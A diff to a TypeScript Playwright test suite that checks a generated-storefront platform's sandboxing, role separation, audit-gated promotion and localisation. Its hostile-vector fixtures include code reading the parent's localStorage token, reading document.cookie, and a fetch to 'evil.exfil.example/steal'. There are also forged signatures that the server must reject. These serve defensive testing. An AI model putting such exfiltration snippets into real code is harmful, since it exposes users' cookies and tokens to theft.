@@ -1,12 +1,15 @@
 /**
- * Real-browser Playwright + Chromium + axe-core verification suite for Phase 4 Glass Platform:
- * - (A4) Hostile generated UI rejection, strict iframe origin="null" isolation, cross-tenant denial, mid-flow mandate revocation, invalid verb denial
- * - Controlled Workspace Renderer in Veyndo Admin Studio + Trusted Host Shell
- * - `same_generator_two_worlds`: (a) DTC Retail in 3 visual directions (editorial/utilitarian/expressive) + (b) Non-shop Equipment Fleet & Holdout Foreign Wasm models across Desktop (1280x800) & Mobile (375x812) + Embed surface, all verified with real axe-core & server-verified OperationReceipts surviving full browser reload.
+ * Browser verification of the Glass platform against a running shop server, with the real quality runner in between:
+ * - hostile and incomplete sources, isolation, role separation, cross-tenant denial, mandate revocation
+ * - nothing goes live without the signed audit of its exact digest; a build, layout or keyboard fault is measured and blocks it
+ * - one generator for a retail shop in three directions and languages (EN, DE, FR; EUR and JPY), a rental fleet and a foreign Wasm model
+ * - locked regions survive a rebuild in another direction in the live frame
+ * - Controlled Workspace Renderer and the design dock in Studio; the dock stays closed for buyers
  */
 import assert from "node:assert/strict";
+import { execFile } from "node:child_process";
 import fs from "node:fs";
-import path from "node:path";
+import { promisify } from "node:util";
 
 type TenantFixture = {
   id: string;
@@ -24,62 +27,12 @@ type GlassFixture = {
   fleetTenant: TenantFixture;
   holdoutTenant: TenantFixture;
   revokedPrincipalId: string;
+  /** Command that starts scripts/glass_qa_runner.py. */
+  runner: string[];
   summaryOut?: string;
 };
 
-function findPlaywrightCorePath(): string {
-  if (process.env.BROWSER_MODULE && fs.existsSync(process.env.BROWSER_MODULE)) {
-    return process.env.BROWSER_MODULE;
-  }
-  const home = process.env.HOME || "/Users/stefanhamann";
-  const linksDir = path.join(home, "Library/Caches/ms-playwright/.links");
-  if (fs.existsSync(linksDir)) {
-    for (const file of fs.readdirSync(linksDir)) {
-      const target = fs.readFileSync(path.join(linksDir, file), "utf8").trim();
-      for (const candidate of [
-        path.join(target, "index.mjs"),
-        path.join(target, "index.js"),
-      ]) {
-        if (fs.existsSync(candidate)) {
-          return candidate;
-        }
-      }
-    }
-  }
-  throw new Error(
-    "Could not locate playwright-core module; set BROWSER_MODULE",
-  );
-}
-
-function findChromiumExecutable(): string | undefined {
-  const home = process.env.HOME || "/Users/stefanhamann";
-  const cacheDir = path.join(home, "Library/Caches/ms-playwright");
-  if (!fs.existsSync(cacheDir)) return undefined;
-  const entries = fs.readdirSync(cacheDir).sort().reverse();
-  for (const name of entries) {
-    if (name.startsWith("chromium_headless_shell-")) {
-      const baseDir = path.join(cacheDir, name);
-      for (const sub of fs.readdirSync(baseDir)) {
-        const exe = path.join(baseDir, sub, "chrome-headless-shell");
-        if (fs.existsSync(exe)) return exe;
-      }
-    }
-  }
-  for (const name of entries) {
-    if (name.startsWith("chromium-")) {
-      const baseDir = path.join(cacheDir, name);
-      for (const sub of fs.readdirSync(baseDir)) {
-        const exe = path.join(
-          baseDir,
-          sub,
-          "Google Chrome for Testing.app/Contents/MacOS/Google Chrome for Testing",
-        );
-        if (fs.existsSync(exe)) return exe;
-      }
-    }
-  }
-  return undefined;
-}
+type Release = { digest: string; runId: string };
 
 async function httpJson(
   base: string,
@@ -109,13 +62,154 @@ async function httpJson(
   return { status: res.status, json: parsed };
 }
 
+const GLASS = "/api/merchant/commerce/glass";
+const LOCKED_HERO = '<p class="vy-tagline">Seit 1904 in Familienhand</p>';
+
+/** Starts a build and checks that it is stored but may not go live yet. */
+async function build(
+  base: string,
+  tenant: TenantFixture,
+  body: Record<string, unknown>,
+): Promise<Release> {
+  const res = await httpJson(base, `${GLASS}/runs`, tenant, {
+    role: "builder",
+    modelLockId: tenant.modelId,
+    ...body,
+  });
+  assert.equal(res.status, 200, JSON.stringify(res.json));
+  assert.deepEqual(res.json.promotion, {
+    allowed: false,
+    reason: "auditMissing",
+  });
+  assert.equal(res.json.run.checks.build, "not_run");
+  assert.equal(res.json.run.checks.browserAudit, "not_run");
+  return { digest: res.json.artifact.digest, runId: res.json.run.id };
+}
+
+/** Lets the real quality runner work off the queue of one shop. */
+async function measure(fixture: GlassFixture, tenant: TenantFixture) {
+  const [command, ...args] = fixture.runner;
+  const { stdout } = await promisify(execFile)(
+    command,
+    [...args, "--base", fixture.base, "--tenant", tenant.id],
+    { maxBuffer: 16 * 1024 * 1024 },
+  );
+  return stdout
+    .split("\n")
+    .filter((line) => line.startsWith("{"))
+    .map((line) => JSON.parse(line) as Record<string, any>);
+}
+
+async function promote(
+  base: string,
+  tenant: TenantFixture,
+  surface: string,
+  expectedActiveDigest: string | null,
+  candidateDigest: string,
+) {
+  return httpJson(base, `${GLASS}/promote`, tenant, {
+    role: "operator",
+    surface,
+    expectedActiveDigest,
+    candidateDigest,
+  });
+}
+
+/** Builds, has the page measured and puts it live, the way a merchant does. */
+async function release(
+  fixture: GlassFixture,
+  tenant: TenantFixture,
+  body: { surface: string } & Record<string, unknown>,
+  expectedActive: string | null = null,
+): Promise<string> {
+  const { digest, runId } = await build(fixture.base, tenant, body);
+  const early = await promote(
+    fixture.base,
+    tenant,
+    body.surface,
+    expectedActive,
+    digest,
+  );
+  assert.equal(early.status, 409, "an unmeasured experience must not go live");
+  const events = await measure(fixture, tenant);
+  const { json } = await httpJson(
+    fixture.base,
+    `${GLASS}/runs/${runId}`,
+    tenant,
+  );
+  assert.equal(json.promotion.allowed, true, JSON.stringify(events));
+  assert.equal(json.run.checks.build.typecheckExitCode, 0);
+  assert.equal(json.run.checks.build.network.denied, true);
+  assert.equal(json.run.sandboxDriver, "local-docker");
+  const live = await promote(
+    fixture.base,
+    tenant,
+    body.surface,
+    expectedActive,
+    digest,
+  );
+  assert.equal(live.status, 200, JSON.stringify(live.json));
+  return digest;
+}
+
+/** Sources of a shop's own frontend; each case breaks exactly one thing in them. */
+function customFrontend(
+  change: { app?: string; css?: string; operations?: string[] } = {},
+) {
+  const operations = change.operations ?? [
+    "commit_agreement",
+    "discover_offers",
+    "request_quote",
+  ];
+  return {
+    "src/App.tsx": `import { useState } from "react";
+import { createFrameBridge, readFrameData, type FrameAction } from "@veyndo/headless";
+import "./app.css";
+
+const bridge = createFrameBridge();
+const actions = readFrameData<FrameAction[]>("vy-actions", []);
+const operations = readFrameData<{ operation: string }[]>("vy-operations", []);
+${change.app ?? ""}
+
+export function App() {
+  const [receipt, setReceipt] = useState("no result yet");
+  const run = async (operation: string) => {
+    const action = actions.find((candidate) => candidate.verb === operation);
+    if (!action) return setReceipt(operation + " is not available");
+    setReceipt(JSON.stringify(await bridge.execute(action, { ...action.defaults })));
+  };
+  return (
+    <main>
+      <h1>Own frontend</h1>
+      {operations.map(({ operation }) => (
+        <button key={operation} type="button" data-operation={operation} onClick={() => void run(operation)}>
+          {operation}
+        </button>
+      ))}
+      <pre data-testid="glass-receipt">{receipt}</pre>
+    </main>
+  );
+}
+`,
+    "src/app.css": `body { margin: 0; font: 16px system-ui; color: #111; background: #fff; }
+main { padding: 16px; }
+button { display: block; margin: 0 0 12px; padding: 10px 16px; }
+pre { white-space: pre-wrap; overflow-wrap: anywhere; }
+${change.css ?? ""}
+`,
+    "src/operations.json": JSON.stringify(
+      operations.map((operation) => ({ operation })),
+    ),
+  };
+}
+
 async function runAxeAudit(
   target: { addScriptTag: Function; evaluate: Function },
   axePath: string,
   label: string,
   contextSelector?: string,
   scriptUrl?: string,
-) {
+): Promise<number> {
   const axeSource = fs.readFileSync(axePath, "utf8");
   const alreadyLoaded = await target.evaluate(() =>
     Boolean((globalThis as any).axe),
@@ -155,6 +249,7 @@ async function runAxeAudit(
       `axe-core failed for ${label} with ${violations.length} violations:\n${summary}`,
     );
   }
+  return violations.length;
 }
 
 async function getIsolatedFrame(page: any): Promise<any> {
@@ -184,6 +279,156 @@ async function dismissPrivacyIfPresent(page: any) {
   }
 }
 
+/** Own frontends with one fault each: the measured result names it and the version cannot go live. */
+async function customFrontends(fixture: GlassFixture, tenant: TenantFixture) {
+  // The fleet model has no catalogue, so its shop page needs a quote and a commitment.
+  const operations = ["commit_agreement", "request_quote"];
+  const cases = [
+    { name: "sound", files: customFrontend({ operations }), fault: null },
+    {
+      name: "typeError",
+      files: customFrontend({
+        operations,
+        app: 'export const total: number = "text";',
+      }),
+      fault: /TS2322/,
+    },
+    {
+      name: "tooWideOnPhones",
+      files: customFrontend({ operations, css: "main { width: 600px; }" }),
+      fault: /mobile: page \(\d+px wide\) does not fit/,
+    },
+    {
+      name: "hiddenOperation",
+      files: customFrontend({
+        operations,
+        css: "[data-operation=commit_agreement] { display: none; }",
+      }),
+      fault: /'commit_agreement' cannot be reached with the keyboard/,
+    },
+    {
+      name: "invisibleFocus",
+      files: customFrontend({ operations, css: "button { outline: none; }" }),
+      fault: /the focus is not visible/,
+    },
+  ];
+  const results: Record<string, unknown> = {};
+  for (const { name, files, fault } of cases) {
+    const { runId } = await build(fixture.base, tenant, {
+      surface: "storefront",
+      customFiles: files,
+    });
+    await measure(fixture, tenant);
+    const { json } = await httpJson(
+      fixture.base,
+      `${GLASS}/runs/${runId}`,
+      tenant,
+    );
+    const { run, promotion } = json;
+    const measuredBuild = run.checks.build;
+    assert.equal(typeof measuredBuild.typecheckExitCode, "number", name);
+    if (fault) {
+      assert.equal(run.state, "failed", name);
+      assert.match(run.error, fault, name);
+      assert.equal(promotion.allowed, false, name);
+      const refused = await promote(
+        fixture.base,
+        tenant,
+        "storefront",
+        null,
+        run.candidateDigest,
+      );
+      assert.equal(refused.status, 409, name);
+    } else {
+      assert.equal(run.state, "verified", run.error ?? name);
+      assert.equal(promotion.allowed, true);
+      const { json: stored } = await httpJson(
+        fixture.base,
+        `${GLASS}/artifacts/${run.candidateDigest}`,
+        tenant,
+      );
+      const names = stored.artifact.sbom.components.map((c: any) => c.name);
+      assert.deepEqual(names, [
+        "@veyndo/headless",
+        "react",
+        "react-dom",
+        "scheduler",
+      ]);
+    }
+    results[name] = {
+      state: run.state,
+      typecheckExitCode: measuredBuild.typecheckExitCode,
+      error: run.error,
+    };
+  }
+  return results;
+}
+
+/** The dock of the merchant preview sends the region the person picked, by list or by click. */
+async function proposeInStudio(adminPage: any) {
+  const frame = await getIsolatedFrame(adminPage);
+  await frame.locator("#studio-bar").waitFor({ state: "visible" });
+  const region = frame.locator("#studio-region");
+  await frame.locator('[data-region="brandHero"]').click();
+  assert.equal(await region.inputValue(), "brandHero");
+  const banner = adminPage.locator('[data-testid="studio-proposal-banner"]');
+  const dismiss = adminPage.locator(
+    '[data-testid="studio-proposal-dismiss-btn"]',
+  );
+  const seen: string[] = [];
+  const preview = adminPage.locator('[data-testid="isolated-glass-iframe"]');
+  for (const picked of ["receipt", "actions"]) {
+    // The dock sticks to the lower edge of the frame; bring that edge into view like a person would.
+    await preview.evaluate((element: Element) =>
+      element.scrollIntoView({ block: "center" }),
+    );
+    await region.selectOption(picked);
+    await frame.locator("#studio-input").fill(`Larger text in ${picked}`);
+    await frame.locator("#studio-submit").click();
+    await banner.waitFor({ state: "visible" });
+    const text = await banner.textContent();
+    assert.ok(text.includes(`: ${picked}`), text);
+    assert.ok(text.includes(`Larger text in ${picked}`), text);
+    seen.push(picked);
+    await dismiss.click();
+  }
+  return { dockVisible: true, proposedRegions: seen };
+}
+
+/** The German page names every control in German and shows each currency with its own decimals. */
+async function quoteInGerman(frame: any) {
+  const visible: string = await frame.evaluate(() => document.body.innerText);
+  assert.match(visible, /Was möchten Sie tun\?/);
+  assert.match(visible, /Vereinbarung abschließen/);
+  assert.doesNotMatch(
+    visible,
+    /Request quote|Quantity|Receipt|Awaiting|Commit agreement|Available actions/i,
+  );
+  const totals: Record<string, string> = {};
+  for (const [offer, shown] of [
+    ["offer-dtc@", "25,00 €"],
+    ["offer-dtc-jpy@", "2.500 ¥"],
+  ]) {
+    const card = frame.locator("article", {
+      has: frame.locator(`[data-action-id^="request_quote:${offer}"]`),
+    });
+    const hint = card.locator('[data-hint$="unitMinor"]').first();
+    assert.equal(normalSpaces(await hint.textContent()), shown);
+    await card.locator("button").click();
+    const summary = frame.locator("#receipt-summary");
+    await summary.getByText(shown.split(" ")[0], { exact: false }).waitFor();
+    assert.ok(
+      normalSpaces(await summary.textContent()).includes(shown),
+      `${offer}: ${await summary.textContent()}`,
+    );
+    totals[offer] = shown;
+  }
+  return { locale: "de", totals };
+}
+
+const normalSpaces = (text: string | null) =>
+  (text ?? "").replace(/[\u00a0\u202f]/g, " ").trim();
+
 async function main() {
   const fixturePath = process.env.GLASS_FIXTURE;
   assert.ok(fixturePath, "GLASS_FIXTURE path env var required");
@@ -200,23 +445,12 @@ async function main() {
     `axe-core missing at ${fixture.axePath}`,
   );
 
-  const pwModulePath = findPlaywrightCorePath();
-  const pw = await import(pwModulePath);
-  const chromium = pw.chromium ?? pw.default?.chromium;
-  assert.ok(chromium, "chromium driver not exported by playwright-core");
-  const bundledExe =
-    typeof chromium.executablePath === "function"
-      ? chromium.executablePath()
-      : "";
-  const executablePath =
-    bundledExe && fs.existsSync(bundledExe)
-      ? bundledExe
-      : findChromiumExecutable();
-
-  const browser = await chromium.launch({
-    headless: true,
-    ...(executablePath ? { executablePath } : {}),
-  });
+  assert.ok(
+    process.env.BROWSER_MODULE,
+    "BROWSER_MODULE required; scripts/testing/browser_driver.py finds the pinned Playwright",
+  );
+  const { chromium } = await import(process.env.BROWSER_MODULE);
+  const browser = await chromium.launch({ headless: true });
 
   const evidence: Record<string, any> = {
     a4HostileAndIsolation: {},
@@ -232,6 +466,7 @@ async function main() {
     const hostileVectors = [
       {
         name: "parent_storage_escape",
+        reason: /window\.parent\.localStorage/,
         files: {
           "dist/index.html":
             '<html><body><script>const x = window.parent.localStorage.getItem("rac-token");</script></body></html>',
@@ -239,6 +474,7 @@ async function main() {
       },
       {
         name: "cookie_and_fs_exfil",
+        reason: /document\.cookie|node:fs/,
         files: {
           "src/Evil.tsx":
             'import fs from "node:fs"; export function E(){ return document.cookie + "sk_live_abc"; }',
@@ -246,12 +482,19 @@ async function main() {
       },
       {
         name: "egress_violation",
+        reason: /egress policy violation/,
         files: {
           "src/Beacon.tsx":
             'export function B(){ return fetch("https://evil.exfil.example/steal"); }',
         },
       },
     ];
+
+    const releaseBefore = await fetch(`${fixture.base}/release/status`);
+    assert.equal(
+      (await releaseBefore.json()).releaseLedger.designAuditsPassed,
+      false,
+    );
 
     for (const vec of hostileVectors) {
       const res = await httpJson(
@@ -263,8 +506,7 @@ async function main() {
           modelLockId: fixture.dtcTenant.modelId,
           directionId: "editorial",
           surface: "storefront",
-          sandboxDriver: "e2b-compatible",
-          customFiles: vec.files,
+          customFiles: { ...customFrontend(), ...vec.files },
         },
       );
       assert.equal(
@@ -272,7 +514,43 @@ async function main() {
         400,
         `hostile vector ${vec.name} should return 400`,
       );
+      assert.match(JSON.stringify(res.json), vec.reason, vec.name);
     }
+
+    // The server derives the mandatory operations; no path accepts sources without them.
+    const incomplete = await httpJson(
+      fixture.base,
+      `${GLASS}/runs`,
+      fixture.dtcTenant,
+      {
+        role: "builder",
+        modelLockId: fixture.dtcTenant.modelId,
+        surface: "storefront",
+        customFiles: customFrontend({
+          app: "// commit_agreement",
+          operations: ["discover_offers", "request_quote"],
+        }),
+      },
+    );
+    assert.equal(incomplete.status, 400, JSON.stringify(incomplete.json));
+    assert.match(
+      JSON.stringify(incomplete.json),
+      /omits the mandatory operation 'commit_agreement'/,
+    );
+
+    // Only the quality runner signs measurements, and only the server issues frame passes.
+    const claim = (signature?: string) =>
+      fetch(`${fixture.base}/api/glass/quality/claim`, {
+        method: "POST",
+        headers: {
+          "content-type": "application/json",
+          ...(signature ? { "x-glass-runner-signature": signature } : {}),
+        },
+        body: JSON.stringify({ runnerId: "intruder" }),
+      });
+    assert.equal((await claim()).status, 401);
+    const now = Math.floor(Date.now() / 1000);
+    assert.equal((await claim(`t=${now},v1=${"0".repeat(64)}`)).status, 401);
 
     // Role separation: operator denied builder codegen; builder denied CAS promotion/rollback
     const opCodegen = await httpJson(
@@ -292,21 +570,28 @@ async function main() {
       "operator must not execute builder codegen",
     );
 
-    const genEditorial = await httpJson(
+    const editorialBody = {
+      brandName: "NordAtelier DTC",
+      directionId: "editorial",
+      surface: "storefront",
+      locale: "en",
+      lockedOverrides: { brandHero: LOCKED_HERO },
+    };
+    const { digest: edDigest } = await build(
       fixture.base,
-      "/api/merchant/commerce/glass/runs",
       fixture.dtcTenant,
-      {
-        role: "builder",
-        modelLockId: fixture.dtcTenant.modelId,
-        brandName: "NordAtelier DTC",
-        directionId: "editorial",
-        surface: "storefront",
-        sandboxDriver: "e2b-compatible",
-      },
+      editorialBody,
     );
-    assert.equal(genEditorial.status, 200, JSON.stringify(genEditorial.json));
-    const edDigest = genEditorial.json.artifact.digest as string;
+    const frameOf = (digest: string, pass = "") =>
+      fetch(
+        `${fixture.base}/store-api/commerce/glass/frame/${fixture.dtcTenant.id}/storefront/${digest}?shop=${fixture.dtcTenant.id}${pass}`,
+      );
+    assert.equal((await frameOf(edDigest)).status, 404, "not live yet");
+    assert.equal(
+      (await frameOf(edDigest, `&pass=${now + 900}.${"0".repeat(64)}`)).status,
+      403,
+      "a forged pass opens nothing",
+    );
 
     const builderPromote = await httpJson(
       fixture.base,
@@ -325,23 +610,77 @@ async function main() {
       "builder must not promote deployments",
     );
 
-    const opPromote = await httpJson(
+    const claimed = await httpJson(
       fixture.base,
-      "/api/merchant/commerce/glass/promote",
+      `${GLASS}/artifacts/${edDigest}/audit`,
+      fixture.dtcTenant,
+      { passed: true, axeViolations: 0 },
+    );
+    assert.equal(claimed.status, 403, "a merchant cannot supply a result");
+    // The same sources yield the same digest, so this release measures the build from above.
+    assert.equal(
+      await release(fixture, fixture.dtcTenant, editorialBody),
+      edDigest,
+    );
+    const audit = await httpJson(
+      fixture.base,
+      `${GLASS}/artifacts/${edDigest}/audit`,
+      fixture.dtcTenant,
+    );
+    assert.equal(audit.json.audit.passed, true);
+    const measured = audit.json.audit.report;
+    assert.equal(measured.result.axeViolations, 0);
+    assert.equal(measured.result.keyboardNavPassed, true);
+    assert.deepEqual(
+      measured.result.viewports.map((v: any) => [v.viewport, v.widthPx]),
+      [
+        ["desktop", 1280],
+        ["tablet", 768],
+        ["mobile", 375],
+      ],
+    );
+    assert.ok(
+      measured.operations.length === 3 &&
+        measured.operations.every((o: any) => o.byKeyboard && o.available),
+      JSON.stringify(measured.operations),
+    );
+    for (const shot of audit.json.screenshots) {
+      const image = await fetch(fixture.base + shot.url, {
+        headers: {
+          Authorization: `Bearer ${fixture.dtcTenant.token}`,
+          "x-tenant": fixture.dtcTenant.id,
+        },
+      });
+      assert.equal(image.headers.get("content-type"), "image/png");
+      const width = Buffer.from(await image.arrayBuffer()).readUInt32BE(16);
+      const expected = measured.result.viewports.find(
+        (v: any) => v.viewport === shot.viewport,
+      ).widthPx;
+      assert.equal(width, expected);
+      assert.equal((await fetch(fixture.base + shot.url)).status, 401);
+    }
+    const releaseAfter = await fetch(`${fixture.base}/release/status`);
+    assert.equal(
+      (await releaseAfter.json()).releaseLedger.designAuditsPassed,
+      true,
+    );
+
+    // Changing a locked region needs the explicit override.
+    const overwrite = await httpJson(
+      fixture.base,
+      `${GLASS}/runs`,
       fixture.dtcTenant,
       {
-        role: "operator",
+        role: "builder",
+        modelLockId: fixture.dtcTenant.modelId,
         surface: "storefront",
-        expectedActiveDigest: null,
-        candidateDigest: edDigest,
+        lockedOverrides: { brandHero: "<p>Other</p>" },
       },
     );
-    assert.equal(opPromote.status, 200, JSON.stringify(opPromote.json));
+    assert.equal(overwrite.status, 409, JSON.stringify(overwrite.json));
 
     // Verify frame endpoint works cleanly without x-tenant header
-    const frameResp = await fetch(
-      `${fixture.base}/store-api/commerce/glass/frame/${fixture.dtcTenant.id}/storefront/${edDigest}?shop=${fixture.dtcTenant.id}`,
-    );
+    const frameResp = await frameOf(edDigest);
     const frameBody = await frameResp.text();
     assert.equal(
       frameResp.status,
@@ -504,6 +843,11 @@ async function main() {
       "SecurityError",
       "parent DOM/localStorage read from iframe must throw SecurityError",
     );
+    assert.equal(
+      await a4Frame.locator("#studio-bar").isVisible(),
+      false,
+      "buyers never see the design dock",
+    );
     await a4Ctx.close();
 
     evidence.a4HostileAndIsolation = {
@@ -525,38 +869,23 @@ async function main() {
     // -------------------------------------------------------------------------
     const dtcBgColors = new Set<string>();
     const directions = ["editorial", "utilitarian", "expressive"] as const;
+    const languages = { editorial: "en", utilitarian: "de", expressive: "fr" };
     let currentExpectedActive: string | null = edDigest;
 
     for (const dir of directions) {
       let dirDigest = edDigest;
       if (dir !== "editorial") {
-        const gen = await httpJson(
-          fixture.base,
-          "/api/merchant/commerce/glass/runs",
+        dirDigest = await release(
+          fixture,
           fixture.dtcTenant,
           {
-            role: "builder",
-            modelLockId: fixture.dtcTenant.modelId,
             brandName: "NordAtelier DTC",
             directionId: dir,
             surface: "storefront",
-            sandboxDriver: "e2b-compatible",
+            locale: languages[dir],
           },
+          currentExpectedActive,
         );
-        assert.equal(gen.status, 200, JSON.stringify(gen.json));
-        dirDigest = gen.json.artifact.digest as string;
-        const prom = await httpJson(
-          fixture.base,
-          "/api/merchant/commerce/glass/promote",
-          fixture.dtcTenant,
-          {
-            role: "operator",
-            surface: "storefront",
-            expectedActiveDigest: currentExpectedActive,
-            candidateDigest: dirDigest,
-          },
-        );
-        assert.equal(prom.status, 200, JSON.stringify(prom.json));
         currentExpectedActive = dirDigest;
       }
 
@@ -599,11 +928,27 @@ async function main() {
         );
         dtcBgColors.add(metrics.bg);
 
+        // The locked hero of the first build stands in every later one, whatever its direction and language.
+        const hero = frame.locator('[data-region="brandHero"]');
+        assert.equal(await hero.getAttribute("data-region-state"), "locked");
+        assert.equal(
+          (await hero.textContent())?.trim(),
+          "Seit 1904 in Familienhand",
+        );
+        assert.equal(
+          await frame.evaluate(() => document.documentElement.lang),
+          languages[dir],
+        );
+
+        if (dir === "utilitarian" && vp.name === "desktop") {
+          evidence.localization = await quoteInGerman(frame);
+        }
+
         let agreementIdAfterReload: string | null = null;
         if (dir === "expressive" && vp.name === "desktop") {
           // Execute Request Quote -> Commit Agreement inside isolated iframe -> full browser reload!
           const quoteBtn = frame
-            .locator('[data-action-id^="request_quote:"]')
+            .locator('[data-action-id^="request_quote:offer-dtc@"]')
             .first();
           await quoteBtn.click();
           await frame
@@ -685,6 +1030,12 @@ async function main() {
       `expected 3 distinct DTC visual palettes, got ${Array.from(dtcBgColors).join(", ")}`,
     );
 
+    // A shop's own frontend passes the same measured build and browser check, and each fault stops it.
+    evidence.customFrontends = await customFrontends(
+      fixture,
+      fixture.fleetTenant,
+    );
+
     // Non-shop worlds driven by exact same unchanged Glass generator!
     for (const nonShop of [
       {
@@ -702,33 +1053,11 @@ async function main() {
         preferWasm: true,
       },
     ]) {
-      const gen = await httpJson(
-        fixture.base,
-        "/api/merchant/commerce/glass/runs",
-        nonShop.tenant,
-        {
-          role: "builder",
-          modelLockId: nonShop.tenant.modelId,
-          brandName: nonShop.brand,
-          directionId: nonShop.direction,
-          surface: "storefront",
-          sandboxDriver: "e2b-compatible",
-        },
-      );
-      assert.equal(gen.status, 200, JSON.stringify(gen.json));
-      const artDigest = gen.json.artifact.digest as string;
-      const prom = await httpJson(
-        fixture.base,
-        "/api/merchant/commerce/glass/promote",
-        nonShop.tenant,
-        {
-          role: "operator",
-          surface: "storefront",
-          expectedActiveDigest: null,
-          candidateDigest: artDigest,
-        },
-      );
-      assert.equal(prom.status, 200, JSON.stringify(prom.json));
+      const artDigest = await release(fixture, nonShop.tenant, {
+        brandName: nonShop.brand,
+        directionId: nonShop.direction,
+        surface: "storefront",
+      });
 
       // Desktop interactive + reload + Mobile responsiveness + axe-core
       const mCtx = await browser.newContext({
@@ -742,7 +1071,11 @@ async function main() {
       await dismissPrivacyIfPresent(mPage);
       const mFrame = await getIsolatedFrame(mPage);
       await mFrame.locator("#actions-root").waitFor({ state: "visible" });
-      await runAxeAudit(mFrame, fixture.axePath, `${nonShop.key}-mobile`);
+      let axeViolations = await runAxeAudit(
+        mFrame,
+        fixture.axePath,
+        `${nonShop.key}-mobile`,
+      );
       const mOverflow = await mFrame.evaluate(
         () => document.documentElement.scrollWidth <= window.innerWidth,
       );
@@ -760,7 +1093,11 @@ async function main() {
       await dismissPrivacyIfPresent(dPage);
       const dFrame = await getIsolatedFrame(dPage);
       await dFrame.locator("#actions-root").waitFor({ state: "visible" });
-      await runAxeAudit(dFrame, fixture.axePath, `${nonShop.key}-desktop`);
+      axeViolations += await runAxeAudit(
+        dFrame,
+        fixture.axePath,
+        `${nonShop.key}-desktop`,
+      );
 
       const quoteLocator = nonShop.preferWasm
         ? dFrame.locator('[data-action-id^="eis.port."]').first()
@@ -808,13 +1145,25 @@ async function main() {
         digest: artDigest,
         agreementId: agrId,
         reloadedFromServer: true,
-        axeViolations: 0,
+        axeViolations,
       };
     }
 
     // -------------------------------------------------------------------------
     // 3. Controlled Workspace Renderer in Admin Studio + Embed surface
     // -------------------------------------------------------------------------
+    await release(fixture, fixture.dtcTenant, {
+      brandName: "NordAtelier Studio",
+      directionId: "editorial",
+      surface: "admin",
+      locale: "en",
+    });
+    // The admin surface carries the merchant's own actions, so no shop address hands it out.
+    const publicAdmin = await fetch(
+      `${fixture.base}/store-api/commerce/glass/active?surface=admin`,
+      { headers: { "x-tenant": fixture.dtcTenant.id } },
+    );
+    assert.equal(publicAdmin.status, 403);
     const adminCtx = await browser.newContext({
       viewport: { width: 1280, height: 800 },
     });
@@ -854,20 +1203,22 @@ async function main() {
       '[data-testid="controlled-workspace-renderer"]',
     );
     await controlledCard.waitFor({ state: "visible" });
-    await runAxeAudit(
+    let adminViolations = await runAxeAudit(
       adminPage,
       fixture.axePath,
       "admin-controlled-renderer",
       '[data-testid="controlled-workspace-renderer"]',
       "/assets/__axe.min.js",
     );
-    await runAxeAudit(
+    adminViolations += await runAxeAudit(
       adminPage,
       fixture.axePath,
       "admin-trusted-shell",
       '[data-testid="trusted-host-shell"]',
       "/assets/__axe.min.js",
     );
+
+    evidence.studioDock = await proposeInStudio(adminPage);
 
     const adminEisLogs: Array<{ url: string; status: number; body: string }> =
       [];
@@ -962,37 +1313,15 @@ async function main() {
     evidence.adminControlledRenderer = {
       rendered: true,
       executedVerb: "inspect_project_lock",
-      axeViolations: 0,
+      axeViolations: adminViolations,
     };
 
     // Embed surface flow
-    const genEmbed = await httpJson(
-      fixture.base,
-      "/api/merchant/commerce/glass/runs",
-      fixture.fleetTenant,
-      {
-        role: "builder",
-        modelLockId: fixture.fleetTenant.modelId,
-        brandName: "Alpine Fleet Embed",
-        directionId: "editorial",
-        surface: "embed",
-        sandboxDriver: "e2b-compatible",
-      },
-    );
-    assert.equal(genEmbed.status, 200);
-    const embedDigest = genEmbed.json.artifact.digest as string;
-    const promEmbed = await httpJson(
-      fixture.base,
-      "/api/merchant/commerce/glass/promote",
-      fixture.fleetTenant,
-      {
-        role: "operator",
-        surface: "embed",
-        expectedActiveDigest: null,
-        candidateDigest: embedDigest,
-      },
-    );
-    assert.equal(promEmbed.status, 200);
+    const embedDigest = await release(fixture, fixture.fleetTenant, {
+      brandName: "Alpine Fleet Embed",
+      directionId: "editorial",
+      surface: "embed",
+    });
 
     const embedCtx = await browser.newContext({
       viewport: { width: 1280, height: 800 },
@@ -1007,7 +1336,11 @@ async function main() {
     await dismissPrivacyIfPresent(embedPage);
     const embedFrame = await getIsolatedFrame(embedPage);
     await embedFrame.locator("#actions-root").waitFor({ state: "visible" });
-    await runAxeAudit(embedFrame, fixture.axePath, "embed-surface");
+    const embedViolations = await runAxeAudit(
+      embedFrame,
+      fixture.axePath,
+      "embed-surface",
+    );
     await embedFrame
       .locator('[data-action-id^="request_quote:"]')
       .first()
@@ -1050,7 +1383,7 @@ async function main() {
       digest: embedDigest,
       agreementId: embedAgrId,
       reloadedFromServer: true,
-      axeViolations: 0,
+      axeViolations: embedViolations,
     };
 
     if (fixture.summaryOut) {
